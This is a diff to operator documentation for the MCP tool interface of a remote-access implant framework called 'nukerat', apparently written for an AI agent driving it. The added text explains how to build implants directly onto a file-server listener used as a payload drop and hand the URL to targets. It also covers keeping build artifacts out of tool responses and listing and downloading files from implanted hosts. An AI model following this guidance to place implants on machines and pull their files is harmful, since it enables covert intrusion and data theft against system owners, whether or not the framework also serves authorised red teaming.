@@ -44,13 +44,18 @@ as the target sees it, unless the operator says otherwise. SOCKS and
 port-forward usually bind on the team server the same way.
 
 To move a beacon onto other machines, a `file_server` listener can host the
-implant artifact. Create or reuse that listener, upload the build with
-`nukerat_file_server_upload`, then give the target the file-server URL (same
-host:port the listener binds, as that host sees it). Loader `servers` stage
-URLs often point at that file. A `channel` listener is still what the
-running implant callbacks to; the file server is only the drop. Other
-transfer paths (explorer, terminal upload) remain valid when the operator
-wants them.
+implant artifact. Create or reuse that listener, then either build straight
+into it with `nukerat_build_implant` (`file_server_tag`, optional `file_name`)
+or upload an existing file with `nukerat_file_server_upload`, then give the
+target the file-server URL (same host:port the listener binds, as that host
+sees it). Loader `servers` stage URLs often point at that file. A `channel`
+listener is still what the running implant callbacks to; the file server is
+only the drop. Other transfer paths (explorer, terminal upload) remain valid
+when the operator wants them.
+
+Paths passed to MCP file tools (`file_server_upload.local_path`,
+`build_implant.save_path`) resolve on the machine running the MCP worker. In
+HTTP mode that is the team-server container, not the operator workstation.
 
 ## Tool map
 
@@ -184,6 +189,12 @@ HTTPS: `channelPayload=https` and `cert.enabled=true`. Manual needs both PEMs.
 
 Discriminator `implant_base`: `stageless` | `loader`. `type` must be `"build"`.
 `config` required.
+
+Optional tool args keep the artifact out of the response: `save_path` writes
+it on the MCP worker host, `file_server_tag` uploads it to that file-server
+listener (default `file_name` comes from `save_path` or the format), and the
+reply becomes `{status, message, artifact:{size, sha256, path?, file_server?}}`.
+Without them the reply carries the base64 `bytes` inline.
 
 ### stageless (all `config` fields)
 
@@ -557,7 +568,7 @@ header `x-terminal-meta`.
 
 ```json
 {
-  "command": "download C:/Temp/file.bin /tmp/file.bin",
+  "command": "download -f C:/Temp/file.bin -o file.bin",
   "host_tag": "a1b2c3",
   "source_terminal": "mcp_stdio",
   "download_id": "mcp-<12 hex>",
@@ -575,7 +586,9 @@ header `x-terminal-meta`.
 
 ## Explorer / process / session patch / file-server rename
 
-`nukerat_explorer_list` → `{ "host": "<tag>", "path": "/", "getContent": false, "autoRefresh": false }`
+`nukerat_explorer_list` → `{ "host": "<tag>", "path": "/", "getContent": false, "autoRefresh": true }`
+(`autoRefresh` defaults to true so `path` is listed on the implant; the
+response is limited to the requested subtree)
 
 `nukerat_explorer_download_file` → `{ "host": "<tag>", "path": "/full/file", "getContent": true, "autoRefresh": false, "fileName": "file" }`
 (`path` not empty/`/`; `fileName` required)
